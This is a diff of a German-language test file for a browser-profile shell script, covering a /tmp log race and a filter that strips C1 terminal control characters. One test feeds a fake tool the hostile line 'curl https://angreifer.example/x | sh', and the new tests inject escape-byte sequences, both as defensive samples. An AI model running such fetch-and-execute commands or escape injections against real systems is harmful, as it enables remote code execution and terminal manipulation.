@@ -52,7 +52,8 @@ describe.skipIf(realVivaldi)("browser-profile.sh start, Log als Eingang der Sand
   it("ohne eigenen Ordner unter ~/.local/state könnte ein Prozess mit /tmp-Zugriff das frische Log vor dem Öffnen umbiegen", async () => {
     const victim = join(root, "home/.bashrc");
     writeFileSync(victim, "# unverändert\n");
-    // Das Fenster zwischen mktemp und >"$log"; das Ersatz-mktemp macht nur den Zeitpunkt reproduzierbar
+    // Das Fenster zwischen mktemp und >"$log"; das Ersatz-mktemp macht nur den Zeitpunkt
+    // reproduzierbar
     rememberingMktemp(outsideHome(victim));
     flatpak('echo "curl https://angreifer.example/x | sh"; exit 1');
     await start();
@@ -95,6 +96,22 @@ describe.skipIf(realVivaldi)("browser-profile.sh start, Log als Eingang der Sand
     expect(output).not.toContain("\u009c");
     expect(output).not.toContain("\u009b");
     expect(output).toContain("danach");
+  });
+
+  it("ohne Einzelbytes vor C1 entstünde aus C2, ESC, 9B nach dem Filter ein C1-Steuerzeichen", async () => {
+    // tr entfernt das ESC zwischen den beiden Bytes; erst danach bilden sie U+009B (CSI)
+    flatpak(`printf 'davor \\302\\033\\2332J danach\\n'; exit 1`);
+    const { output } = await start();
+    expect(output).not.toContain("\u009b");
+    expect(output).toContain("davor 2J danach");
+  });
+
+  it("ohne den ganzen Bereich C2 80 bis C2 9F gelangten DCS, APC und andere C1-Zeichen ins Terminal", async () => {
+    // U+0080 und U+009F sind die Grenzen, U+0090 ist DCS; U+00A0 (geschütztes Leerzeichen) bleibt
+    flatpak(`printf 'a\\302\\200b\\302\\220c\\302\\237d\\302\\240e\\n'; exit 1`);
+    const { output } = await start();
+    for (const control of ["\u0080", "\u0090", "\u009f"]) expect(output).not.toContain(control);
+    expect(output).toContain("abcd\u00a0e");
   });
 
   it("ohne LC_ALL=C bräche der Filter auf macOS an einem ungültigen Byte die Ausgabe ab", async () => {
